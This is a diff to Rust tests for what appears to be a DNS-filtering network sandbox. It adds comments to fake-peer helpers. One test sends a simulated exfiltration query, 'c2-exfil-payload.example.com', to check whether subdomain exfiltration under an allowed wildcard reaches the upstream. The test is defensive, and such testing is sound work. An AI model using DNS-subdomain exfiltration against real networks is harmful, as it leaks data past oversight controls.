@@ -105,6 +105,8 @@ fn spawn_upstream(answer_ip: Ipv4Addr) -> std::io::Result<FakeUpstream> {
                 q.push(name);
             }
             if let Some(answer) = build_answer(&msg, qtype, answer_ip) {
+                // A fake peer: the other side can be gone, and the test checks
+                // what arrives, not this result.
                 let _ = socket.send_to(&answer, src);
             }
         }
@@ -223,6 +225,8 @@ fn spawn_victim(banner: &'static [u8]) -> std::io::Result<SocketAddr> {
     std::thread::spawn(move || {
         for stream in listener.incoming() {
             let Ok(mut stream) = stream else { continue };
+            // A fake peer: the other side can be gone, and the test checks
+            // what arrives, not this result.
             let _ = stream.write_all(banner);
         }
     });
@@ -284,6 +288,7 @@ async fn inherent_dns_subdomain_exfil_under_allowed_wildcard() {
     let query = build_query("c2-exfil-payload.example.com", 1);
     client.send_to(&query, dns).expect("send");
     let mut buf = [0u8; 512];
+    // The test checks what reaches the upstream, not the answer.
     let _ = client.recv_from(&mut buf);
     tokio::time::sleep(Duration::from_millis(100)).await;
     let forwarded = {
